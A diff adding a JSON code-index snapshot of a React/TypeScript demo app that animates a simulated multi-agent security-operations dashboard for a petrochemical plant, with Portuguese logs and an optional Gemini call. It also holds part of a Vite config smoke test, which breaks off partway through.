@@ -1,0 +1,2051 @@
+{
+  "schema_version": 1,
+  "repository": {
+    "revision": null,
+    "baseRevision": "de1e639162f0e17d72b741616fd50e5374e0f5bf",
+    "sourceKind": "working-tree",
+    "root": ".",
+    "url": "https://github.com/matheusmendes720/AXE-Guard_Muilti_Agents-Shell.git",
+    "language": "ts",
+    "adapter": "typescript@5.9.3",
+    "adapterRevision": 30,
+    "snapshotId": "e2bf9465cf5bc3b403bd4b94dbdf59cb048dc07267596832b66c7a61b5629132"
+  },
+  "languageScope": {
+    "language": "ts",
+    "sdk": {
+      "version": "5.9.3",
+      "source": "bundled",
+      "status": "fallback"
+    },
+    "sdks": [
+      {
+        "version": "5.9.3",
+        "source": "bundled",
+        "status": "fallback",
+        "packagePath": null
+      }
+    ],
+    "projects": [
+      {
+        "config": "tsconfig.json",
+        "optionsDigest": "1db88375c5d1ebea9e197157ddbe09eac356ba96c4a2a9027d70bba5e7519d9e",
+        "selectionDigest": "44136fa355b3678a1146ad16f7e8649e94fb4fc21fe77e8310c060f61caaff8a",
+        "files": [
+          "src/App.tsx",
+          "src/__tests__/smoke.test.ts",
+          "src/main.tsx",
+          "src/simulationData.ts",
+          "src/types.ts",
+          "vite.config.ts"
+        ],
+        "members": [
+          "src/App.tsx",
+          "src/__tests__/smoke.test.ts",
+          "src/main.tsx",
+          "src/simulationData.ts",
+          "src/types.ts",
+          "vite.config.ts"
+        ],
+        "sdkIndex": 0,
+        "sdkVersion": "5.9.3"
+      }
+    ],
+    "excludedByProject": [],
+    "limitations": []
+  },
+  "files": [
+    {
+      "path": "src/App.tsx",
+      "loc": 600,
+      "role": "source",
+      "sourceText": "import { useState, useEffect, useRef } from 'react';\r\nimport { motion, AnimatePresence } from 'motion/react';\r\nimport { \r\n  Shield, \r\n  Terminal, \r\n  BarChart3, \r\n  AlertTriangle, \r\n  Cpu, \r\n  Lock, \r\n  Activity, \r\n  Database,\r\n  CheckCircle2,\r\n  Globe\r\n} from 'lucide-react';\r\nimport { GoogleGenAI } from '@google/genai';\r\nimport { SOCPhase, SOCState, LogEntry, ThreatEvent } from './types';\r\nimport { MOCK_THREATS, AGENT_LIST } from './simulationData';\r\n\r\n// --- Componentes de Interface AxeGuard ---\r\n\r\n/**\r\n * @component AxeTorch\r\n * Representação visual estética da \"Tocha de Segurança\" do PetroShield.\r\n * Utiliza Framer Motion para simular cintilação e brilho atmosférico.\r\n */\r\nconst AxeTorch = () => {\r\n  return (\r\n    <div className=\"relative w-16 h-24 flex items-center justify-center\">\r\n      <motion.div\r\n        animate={{\r\n          scale: [1, 1.1, 0.9, 1.05, 1],\r\n          opacity: [0.8, 1, 0.9, 1, 0.8],\r\n        }}\r\n        transition={{ repeat: Infinity, duration: 0.15 }}\r\n        className=\"absolute bottom-10 w-8 h-8 rounded-full bg-petro-orange blur-lg\"\r\n      />\r\n      <motion.div\r\n        animate={{\r\n          height: [30, 45, 35, 50, 40],\r\n          y: [0, -5, 0, -8, 0],\r\n        }}\r\n        transition={{ repeat: Infinity, duration: 0.2 }}\r\n        className=\"absolute bottom-10 w-6 bg-gradient-to-t from-petro-orange via-orange-400 to-matrix-green rounded-full opacity-80\"\r\n        style={{ filter: 'blur(4px)' }}\r\n      />\r\n      <div className=\"absolute bottom-0 w-4 h-12 bg-gray-800 rounded-b-sm border-t-2 border-gray-600 shadow-xl z-10\" />\r\n      <div className=\"absolute bottom-10 w-6 h-1 bg-petro-orange z-20\" />\r\n    </div>\r\n  );\r\n};\r\n\r\n/**\r\n * @component TerminalWindow\r\n * Janela TUI (Terminal User Interface) para stream de logs em tempo real.\r\n * Implementa auto-scroll dinâmico e tipagem visual baseada no agente emissor.\r\n * Funciona como o \"Feed de Auditoria\" da BFF em memória.\r\n */\r\nconst TerminalWindow = ({ logs }: { logs: LogEntry[] }) => {\r\n  const scrollRef = useRef<HTMLDivElement>(null);\r\n\r\n  useEffect(() => {\r\n    if (scrollRef.current) {\r\n      scrollRef.current.scrollTop = scrollRef.current.scrollHeight;\r\n    }\r\n  }, [logs]);\r\n\r\n  return (\r\n    <div className=\"flex-1 overflow-hidden tui-border bg-black/80 flex flex-col font-mono text-sm shadow-[0_0_15px_rgba(0,255,65,0.1)]\">\r\n      <div className=\"bg-matrix-green/10 px-3 py-1 flex justify-between items-center border-b border-matrix-green/30\">\r\n        <div className=\"flex items-center gap-2\">\r\n          <Terminal size={14} className=\"text-matrix-green\" />\r\n          <span className=\"text-matrix-green text-xs font-bold uppercase tracking-widest\">\r\n            AxeGuard_Orchestrator_v2.0 [LIVE]\r\n          </span>\r\n        </div>\r\n        <div className=\"flex gap-2\">\r\n          <div className=\"w-2 h-2 rounded-full bg-cyber-red animate-pulse\" />\r\n          <div className=\"w-2 h-2 rounded-full bg-amber-400\" />\r\n          <div className=\"w-2 h-2 rounded-full bg-matrix-green\" />\r\n        </div>\r\n      </div>\r\n      \r\n      <div \r\n        ref={scrollRef}\r\n        className=\"flex-1 p-3 overflow-y-auto space-y-1 custom-scrollbar\"\r\n      >\r\n        {logs.map((log) => {\r\n          let textColor = 'text-white';\r\n          if (log.type === 'agent') textColor = 'text-amber-400';\r\n          if (log.type === 'alert') textColor = 'text-cyber-red font-bold';\r\n          if (log.type === 'tool') textColor = 'text-cyber-cyan italic';\r\n          if (log.type === 'rag') textColor = 'text-purple-400';\r\n          if (log.type === 'system') textColor = 'text-matrix-green/70';\r\n\r\n          return (\r\n            <motion.div \r\n              key={log.id}\r\n              initial={{ opacity: 0, x: -5 }}\r\n              animate={{ opacity: 1, x: 0 }}\r\n              className={`flex gap-3 items-start ${textColor}`}\r\n            >\r\n              <span className=\"text-matrix-green/40 whitespace-nowrap\">[{log.timestamp}]</span>\r\n              <span className=\"text-cyber-cyan/60 min-w-[120px] uppercase\">[{log.agent}]</span>\r\n              <span className=\"flex-1 break-words\">{log.message}</span>\r\n            </motion.div>\r\n          );\r\n        })}\r\n      </div>\r\n\r\n      <div className=\"p-2 border-t border-matrix-green/20 bg-matrix-green/5 flex gap-2 text-xs\">\r\n        <span className=\"text-matrix-green font-bold\">axeguard@soc:~$</span>\r\n        <span className=\"text-matrix-green/60 animate-pulse\">|</span>\r\n        <div className=\"flex-1\" />\r\n        <span className=\"text-white/40\">NODE_COUNT: 06</span>\r\n        <span className=\"text-white/40\">|</span>\r\n        <span className=\"text-white/40\">DLP_ACTIVE: TRUE</span>\r\n      </div>\r\n    </div>\r\n  );\r\n};\r\n\r\n/**\r\n * @component MetricCard\r\n * Widget de visualização de KPI (Key Performance Indicator).\r\n * Utilizado para exibir métricas protegidas e ROI de segurança na Dashboard.\r\n */\r\nconst MetricCard = ({ title, value, unit, icon: Icon, colorClass = \"text-matrix-green\" }: any) => (\r\n  <div className=\"tui-border bg-black/40 p-3 space-y-1 relative overflow-hidden group\">\r\n    <div className={`absolute top-0 right-0 p-2 opacity-20 group-hover:opacity-40 transition-opacity`}>\r\n      <Icon size={24} className={colorClass} />\r\n    </div>\r\n    <div className=\"text-[10px] text-gray-400 uppercase tracking-widest font-bold\">{title}</div>\r\n    <div className=\"flex items-baseline gap-1\">\r\n      <span className={`text-2xl font-bold ${colorClass}`}>{value}</span>\r\n      <span className=\"text-[10px] text-gray-500\">{unit}</span>\r\n    </div>\r\n  </div>\r\n);\r\n\r\ninterface AgentStatusProps {\r\n  key?: string;\r\n  agent: {\r\n    id: string;\r\n    name: string;\r\n    task: string;\r\n  };\r\n  phase: SOCPhase;\r\n}\r\n\r\n/**\r\n * @component AgentStatusCard\r\n * Representação dinâmica do ciclo de vida de um agente autônomo.\r\n * Gerencia estados visuais (IDLE vs ATIVO) e animações de processamento.\r\n * Implementa lógica de \"Saúde do Agente\" e indicadores de CPU.\r\n */\r\nconst AgentStatusCard = ({ agent, phase }: AgentStatusProps) => {\r\n  const getAgentDetails = () => {\r\n    switch (agent.id) {\r\n      case 'SUPERVISOR':\r\n        if (phase === 'INITIALIZING') return { status: 'INICIALIZANDO', active: true, color: 'text-accent-blue', icon: Cpu };\r\n        if (['RESPOND', 'LESSONS_LEARNT'].includes(phase)) return { status: 'ORQUESTRANDO', active: true, color: 'text-accent-blue', icon: Activity };\r\n        return { status: 'IDLE', active: false, color: 'text-text-muted', icon: Shield };\r\n      case 'EDGE_DLP':\r\n        if (phase === 'MONITOR') return { status: 'ESCANEANDO', active: true, color: 'text-accent-amber', icon: Activity };\r\n        if (phase === 'DETECT') return { status: 'ALERTA', active: true, color: 'text-accent-red', icon: AlertTriangle };\r\n        if (phase === 'RESPOND') return { status: 'ISOLANDO', active: true, color: 'text-accent-red', icon: Lock };\r\n        if (phase === 'IR_RECOVERY') return { status: 'PATCHING', active: true, color: 'text-accent-green', icon: CheckCircle2 };\r\n        return { status: 'IDLE', active: false, color: 'text-text-muted', icon: Shield };\r\n      case 'RAG_INTEL':\r\n        if (phase === 'ANALYSE') return { status: 'CONSULTANDO', active: true, color: 'text-accent-blue', icon: Database };\r\n        return { status: 'SINCRONIZADO', active: false, color: 'text-accent-green', icon: CheckCircle2 };\r\n      case 'THREAT_HUNTER':\r\n        if (phase === 'HUNT') return { status: 'CAÇANDO', active: true, color: 'text-accent-blue', icon: Activity };\r\n        return { status: 'IDLE', active: false, color: 'text-text-muted', icon: Shield };\r\n      default:\r\n        return { status: 'IDLE', active: false, color: 'text-text-muted', icon: Shield };\r\n    }\r\n  };\r\n\r\n  const details = getAgentDetails();\r\n  const Icon = details.icon;\r\n\r\n  return (\r\n    <div className={`flex items-center justify-between p-3 bg-white/5 border-l-4 rounded-r-sm transition-all duration-300 ${details.active ? 'border-accent-blue bg-accent-blue/5' : 'border-border-dim opacity-60'}`}>\r\n      <div className=\"flex items-center gap-3\">\r\n        <div className=\"relative\">\r\n          {details.active && (\r\n            <motion.div\r\n              animate={{ scale: [1, 1.5, 1], opacity: [0.5, 0, 0.5] }}\r\n              transition={{ repeat: Infinity, duration: 2 }}\r\n              className={`absolute inset-0 rounded-full blur-sm ${details.color.replace('text-', 'bg-')}`}\r\n            />\r\n          )}\r\n          <div className={`relative p-2 rounded-full bg-black/40 border border-white/10 ${details.active ? details.color : 'text-text-muted'}`}>\r\n            <Icon size={14} />\r\n          </div>\r\n        </div>\r\n        \r\n        <div className=\"flex flex-col\">\r\n          <span className=\"text-[12px] font-bold tracking-tight\">{agent.name}</span>\r\n          <div className=\"flex items-center gap-2 mt-0.5\">\r\n            <div className=\"w-16 h-1 bg-white/10 rounded-full overflow-hidden\">\r\n              {details.active ? (\r\n                <motion.div \r\n                  animate={{ width: ['40%', '80%', '60%'] }}\r\n                  transition={{ repeat: Infinity, duration: 1.5 }}\r\n                  className=\"h-full bg-accent-blue\" \r\n                />\r\n              ) : (\r\n                <div className=\"h-full w-[20%] bg-text-muted\" />\r\n              )}\r\n            </div>\r\n            <span className=\"text-[8px] text-text-muted uppercase\">Saúde: 98%</span>\r\n          </div>\r\n        </div>\r\n      </div>\r\n\r\n      <div className=\"flex flex-col items-end gap-1\">\r\n        <span className={`font-mono text-[10px] px-2 py-0.5 rounded uppercase tracking-wider ${details.active ? `${details.color} bg-white/10` : 'text-text-muted bg-white/5'}`}>\r\n          {details.status}\r\n        </span>\r\n        {details.active && (\r\n          <div className=\"flex gap-0.5\">\r\n            {[1, 2, 3].map(i => (\r\n              <motion.div\r\n                key={i}\r\n                animate={{ height: [2, 8, 4] }}\r\n                transition={{ repeat: Infinity, duration: 0.5, delay: i * 0.1 }}\r\n                className={`w-0.5 ${details.color.replace('text-', 'bg-')}`}\r\n              />\r\n            ))}\r\n          </div>\r\n        )}\r\n      </div>\r\n    </div>\r\n  );\r\n};\r\n\r\n// --- Main App ---\r\n\r\nexport default function App() {\r\n  const [state, setState] = useState<SOCState>({\r\n    phase: 'INITIALIZING',\r\n    currentIncident: null,\r\n    logs: [],\r\n    metrics: {\r\n      threatsBlocked: 1242,\r\n      uptimeEvaded: 48,\r\n      moneySafeguarded: 580000,\r\n      complianceStatus: 94,\r\n      networkHealth: 98.4\r\n    },\r\n    connectedAgents: AGENT_LIST\r\n  });\r\n\r\n  const aiRef = useRef<any>(null);\r\n\r\n  useEffect(() => {\r\n    let cancelled = false;\r\n    if (process.env.GEMINI_API_KEY) {\r\n      aiRef.current = new GoogleGenAI({ apiKey: process.env.GEMINI_API_KEY });\r\n    }\r\n    \r\n    // Logs Iniciais\r\n    addLog('system', 'PetroShield_Core', 'Inicializando Framework Multi-Agente AxeGuard...');\r\n    const t1 = setTimeout(() => !cancelled && addLog('system', 'PetroShield_Core', 'Carregando Subgrafos: [Supervisor, Edge_DLP, RAG_Intel, CLevel_Reporter, Threat_Hunter]'), 500);\r\n    const t2 = setTimeout(() => !cancelled && addLog('system', 'PetroShield_Core', 'Monitorando Telemetria SCADA (Nó Camaçari) na porta 443...'), 1000);\r\n    const t3 = setTimeout(() => !cancelled && startCycle(), 2000);\r\n    return () => {\r\n      cancelled = true;\r\n      clearTimeout(t1);\r\n      clearTimeout(t2);\r\n      clearTimeout(t3);\r\n    };\r\n  }, []);\r\n\r\n  const addLog = (type: LogEntry['type'], agent: string, message: string) => {\r\n    const newLog: LogEntry = {\r\n      id: Math.random().toString(36).substr(2, 9),\r\n      timestamp: new Date().toLocaleTimeString('pt-BR'),\r\n      agent,\r\n      message,\r\n      type\r\n    };\r\n    setState(prev => ({\r\n      ...prev,\r\n      logs: [...prev.logs, newLog].slice(-100)\r\n    }));\r\n  };\r\n\r\n  const updatePhase = (phase: SOCPhase) => setState(prev => ({ ...prev, phase }));\r\n\r\n  /**\r\n   * Gera uma análise heurística local quando a IA atinge o limite de taxa (429)\r\n   * ou quando o sistema prefere processamento \"on-edge\".\r\n   */\r\n  const getHeuristicAnalysis = (threat: ThreatEvent) => {\r\n    const insights = [\r\n      `Anomalia detectada em ${threat.source}. Assinatura de comportamento sugere ${threat.type}. Recomendado isolamento imediato.`,\r\n      `Padrão de tráfego em ${threat.source} correlaciona-se com táticas de ${threat.severity === 'CRITICAL' ? 'Exfiltração Ativa' : 'Reconhecimento'}.`,\r\n      `Integridade de dados em risco em ${threat.source}. Protocolo LockShield sugere verificação de firmware CRC.`,\r\n      `Alerta de alta severidade em ${threat.source}. Vetor de ataque: ${threat.type}. Acionando camadas de defesa proativa.`,\r\n      `Insight Heurístico: Bloqueio Zero-Trust recomendado para conter a propagação de ${threat.type}.`\r\n    ];\r\n    return insights[Math.floor(Math.random() * insights.length)];\r\n  };\r\n\r\n  const startCycle = async () => {\r\n    // 0. HUNT (PROACTIVE PHASE)\r\n    updatePhase('HUNT');\r\n    addLog('system', 'Supervisor', 'Redirecionando ciclo para estado de `CAÇA` proativa...');\r\n    addLog('agent', 'Threat_Hunter', 'Executando varredura heurística em busca de anomalias em rede...');\r\n    addLog('tool', 'Threat_Hunter', 'Mapeando vetores de ataque potenciais e spot firewalls ativos.');\r\n    \r\n    await wait(3000);\r\n    \r\n    // Implementar lógica onde o Hunter pode ou não encontrar algo\r\n    const foundSomething = Math.random() > 0.3;\r\n\r\n    if (foundSomething) {\r\n      addLog('alert', 'Threat_Hunter', '[INCIDENTE_DETECTADO] Padrão malicioso identificado em zona de baixa confiança!');\r\n      await wait(1000);\r\n      \r\n      // 1. MONITOR\r\n      updatePhase('MONITOR');\r\n      addLog('system', 'Supervisor', 'Iniciando monitoramento intensivo de fluxo de dados...');\r\n      addLog('tool', 'Edge_DLP', 'Ingerindo Fluxo IoT: 4.8 MB/s do Polo Petroquímico de Camaçari.');\r\n      \r\n      await wait(2000);\r\n\r\n      // 2. DETECT\r\n      const threat = MOCK_THREATS[Math.floor(Math.random() * MOCK_THREATS.length)];\r\n      setState(prev => ({ ...prev, currentIncident: threat, phase: 'DETECT' }));\r\n      addLog('alert', 'Edge_DLP', `[ALERTA_CRÍTICO] ${threat.type} detectado em ${threat.source}`);\r\n      addLog('agent', 'Edge_DLP', `Combinando assinatura de anomalia para: ${threat.description}`);\r\n\r\n      await wait(2500);\r\n\r\n      // 3. ANALYSE (AI Driven with Heuristic Fallback)\r\n      updatePhase('ANALYSE');\r\n      addLog('system', 'RAG_Intel', 'Executando context_engineering_chain...');\r\n      addLog('rag', 'RAG_Intel', 'Consultando Banco de Dados MITRE ICS e Arquivos Forenses Internos...');\r\n      \r\n      let aiAnalysis = getHeuristicAnalysis(threat);\r\n      let usingAI = false;\r\n\r\n      if (aiRef.current) {\r\n          try {\r\n              const resp = await aiRef.current.models.generateContent({\r\n                  model: 'gemini-3-flash-preview',\r\n                  contents: `Analise esta ameaça de cibersegurança em um contexto técnico de óleo e gás: ${threat.description}. Seja conciso, responda apenas 1 frase curta em português sem negrito.`,\r\n              });\r\n              if (resp.text) {\r\n                aiAnalysis = resp.text;\r\n                usingAI = true;\r\n              }\r\n          } catch (e: any) {\r\n              console.warn(\"AI Analysis Failed. Falling back to Heuristic Mode.\", e);\r\n              if (e?.status === 429 || (e?.message && e.message.includes('429'))) {\r\n                  addLog('system', 'RAG_Intel', 'AVISO: Limite de cota atingido. Mudando para MODO HEURÍSTICO LOCAL.');\r\n              } else {\r\n                  addLog('system', 'RAG_Intel', 'Falha na conexão neural. Acionando análise de backup.');\r\n              }\r\n          }\r\n      }\r\n      addLog('agent', 'RAG_Intel', `${usingAI ? 'INSIGHT IA' : 'ANÁLISE HEURÍSTICA'}: ${aiAnalysis}`);\r\n\r\n      await wait(4000); // Increased wait to slow down and protect quota\r\n\r\n      // 4. RESPOND\r\n      updatePhase('RESPOND');\r\n      addLog('agent', 'Supervisor', 'Escalando protocolo de extração. Roteando para subgrafo de `RESPOSTA`.');\r\n      addLog('tool', 'Edge_DLP', `AÇÃO: Executando Ferramenta block_port_and_isolate_subnet(target_ip=\"${threat.source}\", strict=True)`);\r\n      addLog('system', 'Edge_DLP', 'Isolando VLAN 40. Propagação interrompida.');\r\n\r\n      await wait(2000);\r\n\r\n      // 5. IR RECOVERY\r\n      updatePhase('IR_RECOVERY');\r\n      addLog('agent', 'Recovery_Engine', 'Atualizando firmware S7-1500. Verificando integridade CRC.');\r\n      addLog('system', 'Recovery_Engine', 'Nó 10.0.0.12 estabilizado. Operações normais retomadas.');\r\n      \r\n      setState(prev => ({\r\n          ...prev,\r\n          metrics: {\r\n              ...prev.metrics,\r\n              threatsBlocked: prev.metrics.threatsBlocked + 1,\r\n              uptimeEvaded: prev.metrics.uptimeEvaded + (Math.random() * 5),\r\n              moneySafeguarded: prev.metrics.moneySafeguarded + 80000,\r\n              complianceStatus: Math.min(100, prev.metrics.complianceStatus + 0.1),\r\n              networkHealth: Math.min(100, Math.max(0, 95 + (Math.random() * 5)))\r\n          }\r\n      }));\r\n\r\n      await wait(3000);\r\n\r\n      // 6. LESSONS LEARNT\r\n      updatePhase('LESSONS_LEARNT');\r\n      addLog('agent', 'CLevel_Reporter', 'Gerando relatório de incidente automatizado para revisão da diretoria.');\r\n      addLog('rag', 'Supervisor', 'Indexando hash de vetor em memória de longo prazo. Vacinação multi-tenant concluída.');\r\n\r\n      await wait(3000);\r\n    } else {\r\n      addLog('system', 'Threat_Hunter', 'Nenhuma ameaça emergente detectada. Mantendo vigilância proativa.');\r\n      setState(prev => ({\r\n        ...prev,\r\n        metrics: {\r\n          ...prev.metrics,\r\n          networkHealth: Math.min(100, prev.metrics.networkHealth + 0.05)\r\n        }\r\n      }));\r\n      await wait(3000);\r\n    }\r\n\r\n    // Reiniciar ciclo\r\n    setTimeout(() => {\r\n        updatePhase('STANDBY');\r\n        addLog('system', 'Supervisor', 'Sistema em repouso. Entrando em modo STANDBY.');\r\n        setTimeout(() => startCycle(), 5000);\r\n    }, 1000);\r\n  };\r\n\r\n  const wait = (ms: number) => new Promise(resolve => setTimeout(resolve, ms));\r\n\r\n  return (\r\n    <div className=\"h-screen w-screen bg-bg flex flex-col relative overflow-hidden text-text-main font-sans\">\r\n      <div className=\"scanline\" />\r\n      \r\n      {/* Header (60px) */}\r\n      <header className=\"h-[60px] bg-surface border-b-2 border-border-dim px-6 flex items-center justify-between shrink-0\">\r\n        <div className=\"flex items-center gap-3\">\r\n          <div className=\"w-8 h-8 bg-accent-blue rounded flex items-center justify-center font-bold text-bg\">AX</div>\r\n          <div className=\"text-lg font-bold tracking-tight\">\r\n            PETROSHIELD <span className=\"font-light opacity-60\">AXEGUARD</span>\r\n          </div>\r\n        </div>\r\n        \r\n        <div className=\"hidden md:flex items-center gap-6 text-[12px] font-mono whitespace-nowrap\">\r\n            <div className=\"flex gap-1\"><span className=\"text-text-muted\">LATÊNCIA:</span> 14ms</div>\r\n            <div className=\"flex gap-1\"><span className=\"text-text-muted\">NÓ:</span> CAMAÇARI_BR_01</div>\r\n            <div className=\"flex gap-1\"><span className=\"text-text-muted\">UPTIME:</span> 184:12:09</div>\r\n            <div className=\"text-accent-green font-bold\"><span className=\"text-text-muted\">PROTOCOLO_SEG:</span> ATIVO</div>\r\n        </div>\r\n      </header>\r\n\r\n      {/* Main Grid: column dimensions */}\r\n      <main className=\"flex-1 grid grid-cols-1 lg:grid-cols-[minmax(320px,44%)_1fr] bg-border-dim gap-[2px] overflow-hidden\">\r\n        \r\n        {/* Painel TUI (Esquerda) */}\r\n        <section className=\"bg-bg p-4 flex flex-col overflow-hidden\">\r\n          <div className=\"tui-toolbar mb-2 pb-1 uppercase\">Stream: Logs_Orquestração_Ao_Vivo v2.5 [PT-BR]</div>\r\n          <TerminalWindow logs={state.logs} />\r\n          \r\n          <div className=\"mt-3 flex gap-2 font-mono text-[13px] items-center\">\r\n            <span className=\"text-accent-green\">axeguard@soc:~$</span>\r\n            <span>node orquestrador.ts --caça-proativa --verbose</span>\r\n            <span className=\"w-2 h-3.5 bg-accent-green animate-pulse\" />\r\n          </div>\r\n        </section>\r\n\r\n        {/* Painel Dashboard (Direita) */}\r\n        <section className=\"bg-surface p-6 flex flex-col gap-6 overflow-y-auto custom-scrollbar\">\r\n          <div>\r\n            <h2 className=\"text-[14px] font-bold uppercase tracking-[2px] text-accent-blue mb-1\">Métricas Executivas</h2>\r\n            <p className=\"text-[11px] text-text-muted\">Tensões na Cadeia de Valor em Tempo Real</p>\r\n          </div>\r\n\r\n          <div className=\"grid grid-cols-2 gap-4\">\r\n            <div className=\"bg-bg border border-border-dim p-4 rounded-lg\">\r\n                <div className=\"text-[10px] uppercase text-text-muted tracking-widest mb-2 font-bold\">Ameaça Atual</div>\r\n                <div className={`text-2xl font-bold font-mono ${state.phase === 'DETECT' ? 'text-accent-red' : 'text-accent-green'}`}>\r\n                    {state.phase === 'DETECT' ? \"CRÍTICA\" : (state.phase === 'HUNT' ? \"CAÇANDO...\" : \"ESTÁVEL\")}\r\n                </div>\r\n            </div>\r\n            <div className=\"bg-bg border border-border-dim p-4 rounded-lg\">\r\n                <div className=\"text-[10px] uppercase text-text-muted tracking-widest mb-2 font-bold\">Perda Evitada</div>\r\n                <div className=\"text-2xl font-bold font-mono\">\r\n                    R$ {(state.metrics.moneySafeguarded/1000).toFixed(0)}K\r\n                </div>\r\n            </div>\r\n            <div className=\"bg-bg border border-border-dim p-4 rounded-lg\">\r\n                <div className=\"text-[10px] uppercase text-text-muted tracking-widest mb-2 font-bold\">Anomalias 24H</div>\r\n                <div className=\"text-2xl font-bold font-mono\">{state.metrics.threatsBlocked.toLocaleString('pt-BR')}</div>\r\n            </div>\r\n            <div className=\"bg-bg border border-border-dim p-4 rounded-lg\">\r\n                <div className=\"text-[10px] uppercase text-text-muted tracking-widest mb-2 font-bold\">Downtime Salvo</div>\r\n                <div className=\"text-2xl font-bold font-mono\">{state.metrics.uptimeEvaded.toFixed(1)}h</div>\r\n            </div>\r\n          </div>\r\n\r\n          {/* Detalhes do Incidente */}\r\n          <AnimatePresence mode=\"wait\">\r\n            {state.currentIncident && (\r\n              <motion.div \r\n                initial={{ opacity: 0, scale: 0.95 }}\r\n                animate={{ opacity: 1, scale: 1 }}\r\n                exit={{ opacity: 0, scale: 0.95 }}\r\n                className=\"bg-black/40 border border-border-dim p-4 space-y-4 relative overflow-hidden\"\r\n              >\r\n                <div className=\"absolute top-0 right-0 p-2 opacity-10\">\r\n                  <Lock size={48} className=\"text-accent-red\" />\r\n                </div>\r\n                \r\n                <h3 className=\"text-xs font-bold text-accent-red uppercase flex items-center gap-2 border-b border-white/10 pb-2\">\r\n                  <AlertTriangle size={14} /> Detalhes do Incidente Proativo\r\n                </h3>\r\n\r\n                <div className=\"grid grid-cols-2 gap-4 text-[11px]\">\r\n                  <div>\r\n                    <div className=\"text-text-muted uppercase text-[9px] mb-0.5\">ID Alerta</div>\r\n                    <div className=\"font-mono text-accent-blue\">{state.currentIncident.id}</div>\r\n                  </div>\r\n                  <div>\r\n                    <div className=\"text-text-muted uppercase text-[9px] mb-0.5\">Severidade</div>\r\n                    <div className={`font-bold ${state.currentIncident.severity === 'CRITICAL' ? 'text-accent-red' : 'text-accent-amber'}`}>\r\n                      {state.currentIncident.severity}\r\n                    </div>\r\n                  </div>\r\n                  <div className=\"col-span-2\">\r\n                    <div className=\"text-text-muted uppercase text-[9px] mb-0.5\">Origem da Ameaça</div>\r\n                    <div className=\"text-white font-bold\">{state.currentIncident.source}</div>\r\n                  </div>\r\n                </div>\r\n\r\n                <div className=\"space-y-1\">\r\n                  <div className=\"text-text-muted uppercase text-[9px]\">Análise Forense Preliminar</div>\r\n                  <div className=\"text-[12px] leading-relaxed bg-white/5 p-2 border border-white/5 rounded italic text-text-main\">\r\n                    \"{state.currentIncident.description}\"\r\n                  </div>\r\n                </div>\r\n\r\n                {state.currentIncident.mitigationSteps && (\r\n                  <div className=\"space-y-2\">\r\n                    <div className=\"text-text-muted uppercase text-[9px] flex justify-between\">\r\n                      <span>Protocolo de Resposta Agente</span>\r\n                      <span className=\"text-accent-green\">Ativo</span>\r\n                    </div>\r\n                    <div className=\"space-y-1\">\r\n                      {state.currentIncident.mitigationSteps.map((step, idx) => (\r\n                        <motion.div \r\n                          key={idx}\r\n                          initial={{ opacity: 0, x: -10 }}\r\n                          animate={{ opacity: 1, x: 0 }}\r\n                          transition={{ delay: idx * 0.2 }}\r\n                          className=\"flex items-start gap-2 text-[10px] text-accent-green font-mono\"\r\n                        >\r\n                          <span className=\"opacity-50 tracking-tighter\">[{idx + 1}]</span>\r\n                          <span>{step}</span>\r\n                        </motion.div>\r\n                      ))}\r\n                    </div>\r\n                  </div>\r\n                )}\r\n              </motion.div>\r\n            )}\r\n          </AnimatePresence>\r\n\r\n          <div className=\"space-y-3\">\r\n            <div className=\"text-[10px] uppercase text-text-muted tracking-widest font-bold\">Pool de Agentes Ativos</div>\r\n            <div className=\"flex flex-col gap-3\">\r\n              {[\r\n                { id: 'SUPERVISOR', name: 'SUPERVISOR_V2', task: 'Lógica de Orquestração' },\r\n                { id: 'THREAT_HUNTER', name: 'THREAT_HUNTER', task: 'Caça Proativa de Ameaças' },\r\n                { id: 'EDGE_DLP', name: 'EDGE_DLP_PROB', task: 'Inspeção Profunda de Pacotes' },\r\n                { id: 'RAG_INTEL', name: 'RAG_INTEL_OPS', task: 'Contextualizador MITRE' },\r\n              ].map(agent => (\r\n                <AgentStatusCard \r\n                  key={agent.id} \r\n                  agent={agent} \r\n                  phase={state.phase} \r\n                />\r\n              ))}\r\n            </div>\r\n          </div>\r\n\r\n          <div className=\"mt-auto pt-6\">\r\n            <div className=\"text-[10px] uppercase text-text-muted tracking-widest mb-3 font-bold\">Cobertura de Táticas MITRE (ICS)</div>\r\n            <div className=\"grid grid-cols-5 gap-1\">\r\n                {['INTR', 'EXEC', 'PERS', 'PRIV', 'EVAS', 'DISC', 'LATM', 'COLL', 'C&C', 'EXFI'].map((code, i) => (\r\n                    <div key={code} className={`aspect-square bg-[#1a1d23] border border-border-dim flex items-center justify-center text-[8px] text-center p-0.5\r\n                      ${[1, 4].includes(i) ? 'bg-accent-red text-white border-[#ff0000]' : ''}\r\n                      ${[0, 2, 6, 9].includes(i) ? 'bg-accent-green/20 text-accent-green border-accent-green' : 'text-[#444]'}\r\n                    `}>\r\n                        {code}\r\n                    </div>\r\n                ))}\r\n            </div>\r\n          </div>\r\n        </section>\r\n      </main>\r\n\r\n      {/* Footer (40px) */}\r\n      <footer className=\"h-[40px] bg-surface border-t border-border-dim px-6 flex items-center justify-between font-mono text-[10px] text-text-muted shrink-0\">\r\n        <div>FONTE_LOGS: /var/log/axeguard/fluxo_agente.log</div>\r\n        <div>CRIPTOGRAFIA: AES-256-GCM [FIPS-140-2]</div>\r\n        <div>HORA DO SISTEMA: {new Date().toISOString().split('T')[0]} {new Date().toLocaleTimeString()} UTC</div>\r\n      </footer>\r\n    </div>\r\n  );\r\n}\r\n"
+    },
+    {
+      "path": "src/__tests__/smoke.test.ts",
+      "loc": 30,
+      "role": "test",
+      "sourceText": "import { describe, it, expect } from 'vitest'\r\nimport { readFileSync } from 'node:fs'\r\nimport { resolve } from 'node:path'\r\n\r\n/**\r\n * AXE-Guard Multi-Agents Shell — smoke test.\r\n *\r\n * Verifies the Vite config still binds the right port and exposes the\r\n * hub-facing /api/health middleware. Runs in CI on every PR.\r\n */\r\n\r\ndescribe('AXE-Guard vite config', () => {\r\n  const configPath = resolve(process.cwd(), 'vite.config.ts')\r\n  const config = readFileSync(configPath, 'utf-8')\r\n\r\n  it('binds port 3001 with strictPort', () => {\r\n    expect(config).toMatch(/port:\\s*3001/)\r\n    expect(config).toMatch(/strictPort:\\s*true/)\r\n  })\r\n\r\n  it('binds on 0.0.0.0 so the hub iframe can reach it', () => {\r\n    expect(config).toMatch(/host:\\s*['\"]0\\.0\\.0\\.0['\"]/)\r\n  })\r\n\r\n  it('exposes a /api/health middleware plugin', () => {\r\n    expect(config).toMatch(/\\/api\\/health/)\r\n    expect(config).toMatch(/Access-Control-Allow-Origin/)\r\n    